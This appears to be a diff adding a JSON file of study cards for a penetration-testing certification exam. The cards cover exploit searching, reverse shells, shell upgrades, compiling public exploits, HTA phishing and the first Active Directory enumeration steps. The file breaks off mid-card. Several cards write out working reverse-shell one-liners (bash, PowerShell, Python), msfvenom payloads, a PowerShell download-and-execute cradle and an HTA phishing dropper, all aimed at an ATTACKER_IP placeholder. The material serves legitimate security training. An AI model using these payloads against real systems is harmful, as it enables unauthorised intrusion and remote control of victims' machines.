@@ -1,0 +1,3515 @@
+[
+ {
+  "id": "v3-sa-25",
+  "phase": "Standalone: Initial Access",
+  "title": "Searchsploit for known CVEs",
+  "description": "Once you have service versions from nmap, search for public exploits. Searchsploit is offline (ExploitDB mirror) — always available during the exam.",
+  "commands": [
+   {
+    "cmd": "searchsploit '<service>' '<version>'",
+    "explanation": "Search the local ExploitDB mirror for the product and version you recorded. If nothing matches, drop the version and search the product alone"
+   },
+   {
+    "cmd": "searchsploit -x '<exploit-id>'",
+    "explanation": "Read the source before you run it. Hardcoded addresses, ports, paths and offsets all need checking, and some published PoCs are destructive"
+   },
+   {
+    "cmd": "searchsploit -m '<exploit-id>'",
+    "explanation": "Copy the exploit into your working directory so you can edit it without touching the mirror"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Exploitation",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/search-exploits.html"
+   },
+   {
+    "label": "ExploitDB",
+    "url": "https://www.exploit-db.com/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   },
+   {
+    "label": "nuclei",
+    "url": "https://github.com/projectdiscovery/nuclei"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Useful OSCP Notes & Commands",
+    "url": "https://falconspy.medium.com/useful-oscp-notes-commands-d71b5eda7b02"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether any service version you recorded has a public exploit you can actually use, before spending time on manual attacks.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Service versions recorded from a targeted -sCV scan. Searchsploit matches on product and version text, so vague input gives vague output",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set, for the searchmap alternatives that scan",
+    "need": "target"
+   }
+  ],
+  "expected": "searchsploit prints a two-column table of exploit titles and paths under /usr/share/exploitdb/, or \"Exploits: No Results\". -m prints the source and destination paths of the copy. -x opens the source in a pager.",
+  "interpretation": "Searchsploit matches words in exploit titles, not a version database, so it will happily return nothing for \"Apache 2.4.49\" while an entry titled \"Apache HTTP Server 2.4.49\" exists. Search the product alone first, then narrow. Multiple terms are ANDed, so each extra word can only reduce the result set. \"No Results\" is a genuine, complete result for that search string and nothing more: it is not evidence the service is current, and it is certainly not evidence the box has no way in. When you do get hits, most of them do not apply here - check the platform and architecture in the title, because a Windows exploit for the same product version is useless against the Linux build, and a remote exploit is a different thing from a local privilege escalation. The version banner itself can lie: a distro-backported package keeps the old version string with the bug fixed, which is why reading the exploit's own version check matters more than the title. The time sink at this stage is working down a list of ten titles in order; pick the one or two that match platform, version and exploit type, and go to the compile-and-modify card.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "One or more exploits that match the product, version and platform - take the best into the compile-and-modify card"
+   },
+   {
+    "set": "done_none",
+    "when": "Searched every recorded service by product name and nothing matches - COMPLETE; the way in is configuration, credentials or the web application"
+   },
+   {
+    "set": "review",
+    "when": "Hits exist but the version or platform is ambiguous - read the source and confirm against the service before committing"
+   },
+   {
+    "set": "blocked",
+    "when": "searchsploit is missing or the mirror is not present - fall back to manual research on the version strings"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "searchsploit --exclude='dos' '<service>'",
+    "explanation": "Drops denial-of-service entries, which are most of the noise on a popular service"
+   },
+   {
+    "cmd": "searchmap $IP",
+    "explanation": "searchmap scans the host and ranks every discovered service against CVE, exploit-probability and known-exploited data",
+    "note": "Not a stock Kali tool, and it produces ranked hypotheses rather than confirmed findings. See its own card."
+   },
+   {
+    "cmd": "searchmap cve CVE-2021-41773",
+    "explanation": "Detail on a single CVE: scoring, affected versions and whether public exploit code exists",
+    "note": "Needs searchmap. The CVE id in the command is an example - substitute the one you care about."
+   },
+   {
+    "cmd": "searchmap research 'Apache httpd 2.4.49'",
+    "explanation": "Research a product and version string without scanning anything",
+    "note": "Needs searchmap."
+   }
+  ],
+  "install": "searchmap (used in three alternatives) is not a stock Kali package; install it before the exam. Searchsploit itself is stock and works offline."
+ },
+ {
+  "id": "v3-sa-26",
+  "phase": "Standalone: Initial Access",
+  "title": "Reverse shell generation & listeners",
+  "description": "Set up your listener FIRST, then trigger the reverse shell. Always try multiple payload types if one doesn't work.",
+  "commands": [
+   {
+    "cmd": "nc -lvnp 443",
+    "explanation": "Listener first, every time. Binding 443 is privileged, so prefix this with sudo or you get Permission denied"
+   },
+   {
+    "cmd": "bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1",
+    "explanation": "Bash reverse shell, the most reliable payload on a Linux target"
+   },
+   {
+    "cmd": "powershell -nop -c \"$c=New-Object Net.Sockets.TCPClient('ATTACKER_IP',443);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII.GetBytes($r)),0,$r.Length)}\"",
+    "explanation": "PowerShell one-liner for a Windows target, downloading nothing and touching no disk"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Exploitation",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/search-exploits.html"
+   },
+   {
+    "label": "ExploitDB",
+    "url": "https://www.exploit-db.com/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "revshells.com",
+    "url": "https://github.com/0dayCTF/reverse-shell-generator"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   },
+   {
+    "label": "pwncat-cs",
+    "url": "https://github.com/calebstewart/pwncat"
+   },
+   {
+    "label": "Penelope handler",
+    "url": "https://github.com/brightio/penelope"
+   }
+  ],
+  "guides": [
+   {
+    "label": "RCE to Shell Techniques",
+    "url": "https://robertscocca.medium.com/%EF%B8%8F%EF%B8%8F-rce-to-shell-techniques-696e55b23fee"
+   },
+   {
+    "label": "OSCP Cheat Sheet (payloads)",
+    "url": "https://medium.com/@cymtrick/oscp-cheat-sheet-5b8aeae085ad"
+   },
+   {
+    "label": "Upgrading Reverse Shells",
+    "url": "https://jonathanh.co.uk/blog/upgrading-reverse-shells"
+   }
+  ],
+  "kind": "check",
+  "objective": "Get a shell back from a target you can already make run one command, using the payload most likely to survive that target's filtering.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Command execution on the target by some route - an upload, an injection, an exploit. This card catches a shell, it does not get you execution",
+    "need": "target"
+   },
+   {
+    "text": "Your own tun0 address substituted for ATTACKER_IP, and the listener running before you trigger anything"
+   }
+  ],
+  "expected": "nc prints \"listening on [any] 443\" and then \"connect to [your IP] from (UNKNOWN) [target] <port>\" when the shell lands. You may get no prompt at all - press Enter and run id or whoami to confirm it is live before doing anything else.",
+  "interpretation": "Two things decide whether this works, and neither is the payload. The first is the port: 443 and 80 are chosen because outbound filtering on a target usually permits them, so a payload that never calls back on a high port is worth retrying on 443 before you change payload. Binding 443 locally needs root, and the command as written has no sudo, so \"Permission denied\" here is your own machine refusing, not the target. The second is the delivery channel. /dev/tcp is a bash feature, so the bash payload fails outright under dash or sh and must be wrapped in bash -c; through a web parameter the redirections and the ampersand need URL-encoding, and an unencoded one is the usual reason a known-good payload does nothing. The PowerShell one-liner is flagged by AMSI and Defender on most current Windows targets, and the symptom is silence rather than an error - base64-encoding it with -enc, or switching to a dropped binary, are the two ways out. A connection that arrives and dies instantly is a payload or architecture problem, not a filtering problem, and tells you to change payload rather than port. Once a shell lands, stabilise it before you explore: a raw shell dies to a stray Ctrl+C and you will not get a second one for free.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Shell caught and confirmed with whoami or id - go straight to the shell-stabilisation card before anything else"
+   },
+   {
+    "set": "review",
+    "when": "Connection arrives and drops immediately, or the listener shows a connect with no usable shell - change payload or architecture, not port"
+   },
+   {
+    "set": "blocked",
+    "when": "Nothing calls back on any payload after confirming the command ran - outbound is filtered; try 443 and 80, then look for a bind shell or a web shell instead"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rlwrap nc -lvnp 443",
+    "explanation": "The same listener wrapped in readline, so you get arrow keys and command history before you have a real TTY",
+    "note": "rlwrap and the stty upgrade dance on the shell-stabilisation card interact badly; pick one."
+   },
+   {
+    "cmd": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"ATTACKER_IP\",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
+    "explanation": "Python reverse shell, for a Linux target whose bash lacks /dev/tcp or where you can only run python"
+   },
+   {
+    "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f elf -o rev.elf",
+    "explanation": "Build a Linux ELF payload to drop and execute, for when you cannot inject a one-liner",
+    "note": "Pairs with the plain nc listener above, not with multi/handler. Check the current exam restrictions on Metasploit yourself."
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev.exe",
+    "explanation": "Build a Windows EXE payload to drop and execute",
+    "note": "Pairs with the plain nc listener above, not with multi/handler. An unmodified msfvenom EXE is heavily signatured and will often be deleted on write."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-27",
+  "phase": "Standalone: Initial Access",
+  "title": "Shell stabilisation",
+  "description": "Raw reverse shells are fragile — no tab completion, Ctrl+C kills them. Upgrade immediately after catching a shell.",
+  "commands": [
+   {
+    "cmd": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'",
+    "explanation": "Step 1, on the target: spawn a PTY. The prompt changing to a real user@host prompt is the sign it worked"
+   },
+   {
+    "cmd": "stty raw -echo; fg",
+    "explanation": "Step 2, in your own Kali terminal after pressing Ctrl+Z: set raw mode and foreground the job. Press Enter once afterwards"
+   },
+   {
+    "cmd": "export TERM=xterm",
+    "explanation": "Step 3, on the target: without TERM set, clear, less and most editors refuse to draw"
+   },
+   {
+    "cmd": "stty rows 40 cols 160",
+    "explanation": "Step 4, on the target: match the terminal size to your real window or vi and less will redraw wrongly"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Exploitation",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/search-exploits.html"
+   },
+   {
+    "label": "ExploitDB",
+    "url": "https://www.exploit-db.com/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "rlwrap",
+    "url": "https://github.com/hanslub42/rlwrap"
+   },
+   {
+    "label": "pwncat-cs",
+    "url": "https://github.com/calebstewart/pwncat"
+   },
+   {
+    "label": "Penelope handler",
+    "url": "https://github.com/brightio/penelope"
+   }
+  ],
+  "guides": [
+   {
+    "label": "RCE to Shell Techniques",
+    "url": "https://robertscocca.medium.com/%EF%B8%8F%EF%B8%8F-rce-to-shell-techniques-696e55b23fee"
+   },
+   {
+    "label": "Stabilizing a Shell - Full TTY",
+    "url": "https://medium.com/@varunrajamirtharaj/stabilizing-a-shell-getting-a-fully-functional-tty-31232897f2f5"
+   },
+   {
+    "label": "Upgrading Reverse Shells",
+    "url": "https://jonathanh.co.uk/blog/upgrading-reverse-shells"
+   }
+  ],
+  "kind": "check",
+  "objective": "Turn a raw non-interactive shell into a full TTY, so that su, ssh, sudo and editors work and Ctrl+C stops killing the session.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A reverse or bind shell already caught",
+    "need": "shell"
+   },
+   {
+    "text": "python3 or script present on the target - check with which python3; which python; which script"
+   },
+   {
+    "text": "You caught the shell in a normal interactive Kali terminal with job control, and not under rlwrap"
+   }
+  ],
+  "expected": "After the PTY spawn the prompt becomes a real shell prompt such as user@host:/var/www$. After stty raw -echo; fg your terminal stops echoing locally, the shell appears to hang, and pressing Enter returns the prompt with working tab completion, arrow keys and a Ctrl+C that interrupts the remote command instead of killing the session.",
+  "interpretation": "The single thing to keep straight is which end each command runs on: the PTY spawn and the TERM and size settings run on the target, while stty raw -echo; fg runs in your own Kali terminal. Running the stty line on the target, or forgetting the Ctrl+C, is what wrecks terminals at this stage. If your local terminal ends up with no echo and garbled output, stty sane or reset recovers it - open a fresh tab rather than fighting it. The upgrade is also conditional on job control in your local shell: inside something non-interactive there is no Ctrl+Z to use, and you are left with the PTY only. A PTY alone is still a large win, so if the raw-mode step will not work, keep the PTY and accept no tab completion. A shell that still dies on Ctrl+C after all four steps did not get a real TTY, whatever the prompt looks like. Do this immediately on catching a shell and before any enumeration: every minute spent in a raw shell is a minute where one keystroke costs you the foothold.",
+  "decision": [
+   {
+    "set": "done",
+    "when": "Full TTY confirmed - tab completion, arrow keys and Ctrl+C all behave, and su or ssh would now work"
+   },
+   {
+    "set": "review",
+    "when": "PTY spawned but the raw-mode step did not take, so there is no tab completion - usable, worth retrying once, not worth losing the shell over"
+   },
+   {
+    "set": "blocked",
+    "when": "No python and no script on the target - stay in the raw shell, avoid Ctrl+C, and run long commands with output redirected to a file"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "script /dev/null -c bash",
+    "explanation": "PTY spawn using script instead of python, for a target with no Python at all",
+    "note": "Newer util-linux is fussier about argument order; if it complains, the same thing is script with -q -c and /dev/null last."
+   },
+   {
+    "cmd": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'\n# Now press Ctrl+Z to background\n# Then type: stty raw -echo; fg\n# Then type: export TERM=xterm-256color\n# Then type: stty rows $(tput lines) cols $(tput cols)",
+    "explanation": "The whole upgrade as one block with the exact keystrokes between steps - the one to copy from when you are tired"
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-27a",
+  "phase": "Standalone: Initial Access",
+  "title": "Compile & modify public exploits",
+  "description": "Exam machines often use slightly outdated software with known CVEs. You must find, modify, and compile public exploits.",
+  "commands": [
+   {
+    "cmd": "searchsploit '<service name>' '<version>'",
+    "explanation": "Find the candidates. Search the product alone first, then narrow by version"
+   },
+   {
+    "cmd": "searchsploit -x '<EXPLOIT_ID>'",
+    "explanation": "Read it before anything else: hardcoded addresses, ports, offsets, URLs and the version range the author actually tested"
+   },
+   {
+    "cmd": "searchsploit -m '<EXPLOIT_ID>'",
+    "explanation": "Copy it locally so your edits do not touch the mirror"
+   },
+   {
+    "cmd": "gcc exploit.c -o exploit -lpthread",
+    "explanation": "Compile the C version. The flags vary per exploit - the comments at the top of the source usually state the exact line"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Exploitation",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/search-exploits.html"
+   },
+   {
+    "label": "ExploitDB",
+    "url": "https://www.exploit-db.com/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Buffer Overflow Prep",
+    "url": "https://medium.com/@zycc2727/breaching-active-directory-oscp-buffer-overflow-prep-overflow-3-75e194ceedaf"
+   }
+  ],
+  "kind": "check",
+  "objective": "Decide whether a public exploit for this service can be made to work here, and get it configured and compiled correctly before firing it.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A product and version from the targeted service scan",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set, and a listener ready if the exploit returns a shell",
+    "need": "target"
+   }
+  ],
+  "expected": "gcc exits silently and leaves an executable, or prints errors naming the missing header or library. A Python exploit normally prints usage text when called with the wrong arguments, which is the cheapest way to learn what it actually expects.",
+  "interpretation": "Most published exploits fail for configuration reasons, not because the target is patched, so separate the two before you give up. The recurring causes, in rough order of frequency: a callback address still set to the author's own IP, a Python 2 script run under Python 3 (print statements and str-versus-bytes on sockets), a target path or endpoint that differs on this install, and a version check inside the script that refuses a banner it would actually work against. Compile errors about missing headers are a Kali problem you can fix; a binary that builds here and segfaults on the target is usually a glibc or architecture mismatch, and -static or compiling on a matching system is the answer. Read the whole file before running it: published PoCs include ones that are destructive, ones that are deliberately sabotaged, and ones that phone home. If an exploit compiles, runs cleanly, and the service does not fall over, that is a real result - the target is probably not vulnerable, and running three more copies of the same CVE is the classic way to lose an hour. The exam machines are built around slightly outdated software, so one carefully fixed exploit beats five fired blind.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Exploit ran and gave execution or a shell - stabilise it and record exactly which version of the exploit and which edits worked"
+   },
+   {
+    "set": "done_none",
+    "when": "Exploit compiled, ran correctly and the target is simply not vulnerable - record it and move to another service"
+   },
+   {
+    "set": "review",
+    "when": "Runs but fails in a way that smells like configuration - wrong offsets, wrong path, wrong Python, wrong callback address. Fix one thing at a time"
+   },
+   {
+    "set": "blocked",
+    "when": "Will not compile or its dependencies are unavailable - find another exploit for the same issue rather than fighting the toolchain"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "python3 exploit.py $IP '<PORT>'",
+    "explanation": "Run a Python exploit against the target",
+    "note": "The port argument here is a placeholder. Edit the script's own target, callback address and port variables as well as the arguments - many PoCs ignore argv for the callback."
+   },
+   {
+    "cmd": "x86_64-w64-mingw32-gcc exploit.c -o exploit.exe -lws2_32",
+    "explanation": "Cross-compile a C exploit for a Windows target from Kali",
+    "note": "-lws2_32 links Winsock; other exploits need different libraries. Read the source's compile line first."
+   },
+   {
+    "cmd": "pip install -r requirements.txt 2>/dev/null; python3 exploit.py",
+    "explanation": "Install the exploit's Python dependencies, then run it",
+    "note": "Current Kali refuses pip into the system Python (externally-managed-environment). Use a venv or the distro package rather than forcing it."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-27b",
+  "phase": "Standalone: Initial Access",
+  "title": "Client-side attacks",
+  "description": "If the target simulates a user opening files (phishing scenario), craft a malicious document or HTA.",
+  "commands": [
+   {
+    "cmd": "python3 -c \"import base64; cmd='powershell -nop -c \\\"IEX(New-Object Net.WebClient).DownloadString(\\'http://ATTACKER_IP/shell.ps1\\')\\\"'; print(base64.b64encode(cmd.encode('utf-16-le')).decode())\"",
+    "explanation": "Build the UTF-16LE base64 blob first. powershell -e requires UTF-16LE, which is what the -16-le encoding here produces"
+   },
+   {
+    "cmd": "python3 -c \"print('<script>new ActiveXObject(\\\"WScript.Shell\\\").Run(\\\"powershell -e <BASE64>\\\");</script>')\" > evil.hta",
+    "explanation": "Write the HTA. The <BASE64> in it is a placeholder - paste the output of the previous command in its place"
+   },
+   {
+    "cmd": "swaks --to victim@$IP --from attacker@evil.com --header 'Subject: Important' --body 'See attached' --attach evil.hta --server $IP",
+    "explanation": "Deliver it over SMTP. --server $IP means the target itself is running the mail service"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Exploitation",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/search-exploits.html"
+   },
+   {
+    "label": "ExploitDB",
+    "url": "https://www.exploit-db.com/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Nishang",
+    "url": "https://github.com/samratashok/nishang"
+   },
+   {
+    "label": "Metasploit Framework",
+    "url": "https://github.com/rapid7/metasploit-framework"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether a simulated user on this target will open something you send, and get execution in that user's context when they do.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Evidence that a user is actually simulated. Without it this is guesswork and nothing will ever fire"
+   },
+   {
+    "text": "Target IP set, and the delivery service identified",
+    "need": "target"
+   },
+   {
+    "text": "Your listener or web server running before you send anything"
+   }
+  ],
+  "expected": "The generator prints one long base64 string. The HTA command writes evil.hta into your current directory. swaks prints the whole SMTP transcript and ends in a 250 acceptance or an explicit rejection code. Your listener shows the callback only if the simulated user actually opens the attachment.",
+  "interpretation": "Encoding is where this quietly fails. powershell -e wants base64 of UTF-16LE; base64 of plain ASCII decodes to garbage and PowerShell exits without saying anything useful, so verify your blob decodes back to the command before you build the HTA. The HTA itself runs through mshta in the user's own context, never as SYSTEM, so a successful callback is a foothold and not an escalation. On any current Windows build, HTA with an ActiveXObject shell call is well-signatured, and the failure mode is total silence - no error reaches you, which is exactly what \"no user is simulated\" also looks like. That ambiguity is the real risk here: an SMTP 250 proves the mail was accepted, nothing more. Confirm the delivery service is real and that --server points at whatever actually relays mail, check the attachment path exists, then give it one payload variation and a few minutes. If nothing comes back, treat client-side as not the route and go back to the services, rather than iterating payloads for an hour. Responder is the other half of this card and answers a different question - whether the host reaches out to you at all.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Callback received, or an NTLMv2 hash captured by Responder - carry the shell or the hash onward"
+   },
+   {
+    "set": "done_none",
+    "when": "Mail accepted with a 250, payload delivered, nothing fired after a fair wait and no evidence a user is simulated - COMPLETE, this is not the route in"
+   },
+   {
+    "set": "review",
+    "when": "SMTP rejected the message or the attachment, or you cannot tell whether anything opened it - fix delivery before blaming the payload"
+   },
+   {
+    "set": "blocked",
+    "when": "No mail service and no other delivery channel, or no user is simulated at all"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "sudo responder -I tun0 -dwv",
+    "explanation": "Capture path rather than delivery path: if anything on the target authenticates outbound to you, Responder collects an NTLMv2 hash",
+    "note": "-I must be your VPN interface. This yields a crackable hash, not a shell, and the hash cannot be passed."
+   }
+  ],
+  "conditional": {
+   "when": "the scenario indicates a user is being simulated - a mail service that accepts messages, a page or brief describing a user who opens attachments, or a host that authenticates outbound"
+  },
+  "install": "swaks may not be present on a minimal Kali install - check with `which swaks` before you need it. Responder is stock."
+ },
+ {
+  "id": "v3-ad-identify",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 1,
+  "env": "kali",
+  "title": "Fingerprint the assigned hosts",
+  "objective": "Establish which of your assigned IPs are alive and what each one runs, before you touch the domain at all.",
+  "description": "Assume-breach hands you target IPs and a credential, but not the domain name, the DC, or which host is which. You discover that by fingerprinting. Scan only the IPs you were assigned.",
+  "prereqs": [
+   {
+    "text": "Assigned target IPs entered in the workspace",
+    "need": "target"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nmap -p88,135,139,389,445,464,636,3268,3389,5985 -sV -Pn $IP",
+    "explanation": "Fingerprints the AD-relevant ports on the ONE host in Target IP — repeat per assigned host"
+   },
+   {
+    "cmd": "sudo nmap -p- --min-rate 4000 -Pn $IP -oN nmap-full-$IP.txt",
+    "explanation": "Full TCP range on this single host, so nothing non-standard is missed"
+   }
+  ],
+  "expected": "A per-host service list. On a DC expect 88 (Kerberos), 389/636 (LDAP), 3268 (Global Catalog) and 445 open together. Member servers usually show 135/139/445 and often 3389 or 5985.",
+  "interpretation": "Each scan above covers the single host currently in Target IP, not the whole set — switch workspace and rerun for each assigned IP. Ports tell you the role: Kerberos and LDAP together mean you are almost certainly looking at a domain controller. Absence of 5985 means nothing about whether a host is a DC.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Every assigned host fingerprinted and its open ports recorded"
+   },
+   {
+    "set": "review",
+    "when": "A host did not respond at all — confirm the IP and that your VPN route is up"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $SUBNET",
+    "explanation": "Sweeps the whole /24 for SMB hosts",
+    "note": "SCOPE WARNING: this reaches beyond your assigned IPs. Only run it if the exam or lab guide puts the subnet in scope."
+   },
+   {
+    "cmd": "nmap -sn $SUBNET",
+    "explanation": "Ping sweep of the /24",
+    "note": "Same scope warning. Prefer scanning the IPs you were actually given."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes – AD",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "guides": [
+   {
+    "title": "Why this is step 0, not /etc/hosts",
+    "text": "You can't write dc01.<domain> into /etc/hosts until you KNOW the domain and DC hostname — and the only way to learn them is to fingerprint the box. One 'nxc smb <ip>' (even with no creds) prints (name:DC01) (domain:corp.local): that's your answer. Scan first, resolve names second, authenticate third."
+   }
+  ],
+  "kind": "check"
+ },
+ {
+  "id": "v4-ad-02-dc",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 2,
+  "env": "kali",
+  "title": "Identify the domain and the domain controller",
+  "objective": "Learn the domain name (FQDN and NetBIOS), the DC hostname, and which assigned IP is the DC.",
+  "description": "Everything downstream — Kerberos, LDAP base DNs, BloodHound — needs the real domain name and the DC address. An unauthenticated SMB probe usually gives you all of it for free.",
+  "prereqs": [
+   {
+    "text": "Hosts fingerprinted (step 1)",
+    "need": "target"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nxc smb $IP",
+    "explanation": "No credential needed: the SMB banner returns hostname, domain and signing state"
+   }
+  ],
+  "expected": "A banner line such as: SMB  $IP  445  DC01  [*] Windows Server 2022 Build 20348 (name:DC01) (domain:corp.local) (signing:True) (SMBv1:False)",
+  "interpretation": "name: is the hostname, domain: is the AD domain. A host advertising Kerberos (88) and LDAP (389) and requiring SMB signing is the domain controller. WinRM (5985) is NOT a requirement for a domain controller — it is merely common in labs, so do not use its presence or absence to decide. Put the domain into the workspace Domain field and mark the DC host Role = AD · DC: every command below then fills in the real values instead of placeholders.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Domain name and DC identified, and both recorded in the workspace"
+   },
+   {
+    "set": "review",
+    "when": "SMB returns a hostname but no domain — the host may be standalone, or signing may block the null probe"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nmap -p389 --script ldap-rootdse $IP",
+    "explanation": "RootDSE leaks the naming context (base DN) without credentials"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$IP -s base -b \"\" namingContexts defaultNamingContext",
+    "explanation": "Anonymous RootDSE read — returns DC=corp,DC=local style base DN"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
+    "explanation": "If the null probe is refused, an authenticated probe returns the same banner"
+   }
+  ],
+  "tools": [],
+  "links": [],
+  "scope": "domain",
+  "kind": "check"
+ },
+ {
+  "id": "v3-ade-0",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 3,
+  "env": "kali",
+  "title": "Resolve names and sync time",
+  "objective": "Make Kerberos usable: the DC resolvable by name, and your clock inside the DC's tolerance.",
+  "description": "Kerberos authenticates to service names, not IPs, and refuses tickets when clocks drift more than five minutes. Both failures look like mysterious auth errors later, so fix them now.",
+  "prereqs": [
+   {
+    "text": "Domain name known (step 2)",
+    "need": "domain"
+   },
+   {
+    "text": "DC host marked Role = AD · DC",
+    "need": "dc"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "echo \"$DC_IP  $DC_HOST.domain.local domain.local $DC_HOST\" | sudo tee -a /etc/hosts",
+    "explanation": "Adds the DC under its FQDN, the bare domain and its short name"
+   },
+   {
+    "cmd": "sudo timedatectl set-ntp off && sudo net time set -S $DC_IP && date",
+    "explanation": "Aligns your clock to the DC via samba, which is what is actually installed",
+    "note": "rdate and ntpdate are not installed on current Kali and have no apt candidate. samba's net is present and does the same job. Turning systemd time sync off first stops it immediately pulling your clock back to real time and re-breaking Kerberos."
+   }
+  ],
+  "expected": "The /etc/hosts line echoed back, and a time value returned by the sync command. `nslookup $DC_HOST.domain.local` or a plain `ping $DC_HOST` should then resolve.",
+  "interpretation": "If Kerberos tools later return KRB_AP_ERR_SKEW your clock has drifted again — re-run the sync. KDC_ERR_S_PRINCIPAL_UNKNOWN or a name that will not resolve usually means the /etc/hosts entry is missing or misspelled. NTLM-based commands (most nxc usage) work without either fix, which is why this step is easy to skip and then painful.",
+  "decision": [
+   {
+    "set": "done",
+    "when": "DC resolves by name and the clock is synced"
+   },
+   {
+    "set": "blocked",
+    "when": "Time sync refused and Kerberos tooling returns skew errors"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "sudo timedatectl set-ntp off && sudo date $(net time system -S $DC_IP)",
+    "explanation": "Same result without net time set, for when you want to see the value first",
+    "note": "rdate is not installed on current Kali. net time system prints the time in the legacy MMDDhhmmCCYY.ss form that date takes as a positional argument - note there is no -s, which that format does not accept."
+   },
+   {
+    "cmd": "echo \"nameserver $DC_IP\" | sudo tee /etc/resolv.conf",
+    "explanation": "Uses the DC as DNS resolver instead of maintaining /etc/hosts by hand",
+    "note": "This replaces your DNS config for the whole box. Keep a copy of the original."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: AD & Pivoting",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-active-directory-and-pivoting-cheat-sheet-af42c46fd67b"
+   }
+  ],
+  "scope": "domain",
+  "kind": "check"
+ },
+ {
+  "id": "v3-ad-0",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 4,
+  "env": "kali",
+  "title": "Validate the starting credential",
+  "objective": "Prove the handed credential actually authenticates to the domain, before building anything on top of it.",
+  "description": "Set the credential as the active cred in Loot first — every command on every card then fills it in automatically. Validate against the DC, because a domain credential that works anywhere works there.",
+  "prereqs": [
+   {
+    "text": "Starting credential saved in Loot and set active",
+    "need": "cred"
+   },
+   {
+    "text": "Domain name known (step 2)",
+    "need": "domain"
+   },
+   {
+    "text": "DC identified (step 2)",
+    "need": "dc"
+   }
+  ],
+  "commands": [
